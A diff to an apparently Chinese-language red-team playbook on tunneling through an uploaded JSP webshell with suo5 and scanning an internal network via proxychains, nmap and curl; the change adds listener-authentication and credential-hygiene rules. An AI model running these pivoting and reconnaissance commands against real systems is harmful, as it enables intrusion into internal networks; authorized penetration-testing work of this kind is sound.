@@ -28,6 +28,22 @@ $SUO5 -t "https://target.example.com/upload/x.jsp" -l 127.0.0.1:1080 --auth user
 # 3) 只走 HTTP 代理（部分工具只支持 http proxy）
 $SUO5 -t "https://target.example.com/upload/x.jsp" -l 127.0.0.1:8081 -m http
 ```
+
+## ⛔ 监听认证铁规则
+
+| 监听地址 | 认证 |
+|---|---|
+| `127.0.0.1` / `[::1]`（仅本机） | 可以不启用认证 |
+| `0.0.0.0` / `::` / 任意非回环地址 | **必须** `--auth user:pass`，否则等于把一个无认证 SOCKS5 开到网络上 |
+
+凭据管理：口令只写在当次命令里，不进 shell 历史（前置空格或 `read -s` 传参）、不写进技能配置、不落 `runs/` 明文；隧道登记 `redteam_tunnel_add` 时也不要写 `--auth` 的明文口令。
+
+```bash
+# 非回环监听的最小写法：口令来自环境变量，命令里不出现明文
+SUO5=$DSH_HOME/redteam/toolkit/suo5/suo5-linux-amd64
+"$SUO5" -t "https://target.example.com/upload/x.jsp" -l 0.0.0.0:1080 --auth "u:$SUO5_PASS"
+```
+
 参数速查：`-t` 目标 shell URL、`-l` 本地监听、`-m socks5|http`、`--auth user:pass`、`-r` 重连间隔、`--debug` 看流量。
 
 ## 通过隧道做内网操作
@@ -35,7 +51,7 @@ $SUO5 -t "https://target.example.com/upload/x.jsp" -l 127.0.0.1:8081 -m http
 # curl 走 socks5
 curl -s --socks5 127.0.0.1:1080 http://10.0.0.5:8080/ -I
 
-# nmap 必须用 -sT（全连接）+ proxychains，或直接 --proxies（新版）
+# nmap 必须用 -sT（全连接）+ proxychains：本机 --proxies 实测被忽略，不要用
 proxychains4 -q nmap -sT -Pn -p 22,80,445,3389,3306,6379,8080 10.0.0.0/24 -oN runs/internal-nmap.txt
 
 # 数据库 / 中间件
